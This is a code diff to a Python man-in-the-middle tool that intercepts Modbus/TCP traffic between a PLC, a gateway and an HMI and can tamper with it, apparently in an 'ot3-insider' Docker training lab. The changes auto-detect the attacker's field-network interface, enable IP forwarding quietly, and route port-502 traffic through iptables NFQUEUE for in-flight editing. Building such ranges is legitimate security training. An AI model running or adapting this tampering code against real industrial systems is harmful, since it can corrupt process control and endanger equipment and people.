@@ -99,12 +99,31 @@ def handle(pkt, mode, new_speed):
     pkt.accept()
 
 
+
+def _field_iface(default="eth1"):
+    """The attacker's NIC on the field network (10.10.1.0/24). Interface names
+    depend on Docker's attach order (eth0 = IT, eth1 = field in ot3-insider),
+    so detect by address instead of trusting a fixed name."""
+    try:
+        import subprocess
+        out = subprocess.run(["ip", "-o", "-4", "addr", "show"],
+                             capture_output=True, text=True, timeout=3).stdout
+        for line in out.splitlines():
+            if "10.10.1." in line:
+                return line.split()[1]
+    except Exception:
+        pass
+    return default
+
+
 def main():
     ap = argparse.ArgumentParser()
-    ap.add_argument("--iface", default="eth0", help="field interface (10.10.1.0/24)")
+    ap.add_argument("--iface", default=None, help="field interface (default: auto-detect the 10.10.1.0/24 NIC)")
     ap.add_argument("--mode", choices=["monitor", "tamper"], default="monitor")
     ap.add_argument("--speed", type=int, default=9999)
     args = ap.parse_args()
+    if not args.iface:
+        args.iface = _field_iface()
 
     print(f"[*] MITM on {args.iface}: PLC {PLC_IP} <-> GW {GW_IP}  mode={args.mode}")
     plc_mac = mac_of(PLC_IP, args.iface)
@@ -116,12 +135,21 @@ def main():
         sys.exit(1)
     print(f"    PLC {PLC_IP}={plc_mac}  GW {GW_IP}={gw_mac}  HMI {HMI_IP}={hmi_mac}")
 
-    # kernel forwards; we edit in the queue
+    # kernel forwards; we edit in the queue. The ot3-insider compose already
+    # sets net.ipv4.ip_forward=1 (sysctls:), so only write it if it is off and
+    # do not alarm the demo if /proc is read-only.
     try:
-        with open("/proc/sys/net/ipv4/ip_forward", "w") as f:
-            f.write("1")
-    except Exception as e:
-        print(f"[!] could not enable ip_forward ({e}); need NET_ADMIN + writable /proc")
+        with open("/proc/sys/net/ipv4/ip_forward") as f:
+            already = f.read().strip() == "1"
+    except Exception:
+        already = False
+    if not already:
+        try:
+            with open("/proc/sys/net/ipv4/ip_forward", "w") as f:
+                f.write("1")
+        except Exception:
+            print("[!] ip_forward is off and /proc is read-only; set it in compose "
+                  "(sysctls: net.ipv4.ip_forward=1) - tampering still works via NFQUEUE")
     subprocess.run(["iptables", "-I", "FORWARD", "-p", "tcp", "--dport", "502",
                     "-j", "NFQUEUE", "--queue-num", str(QUEUE_NUM)], check=False)
     subprocess.run(["iptables", "-I", "FORWARD", "-p", "tcp", "--sport", "502",
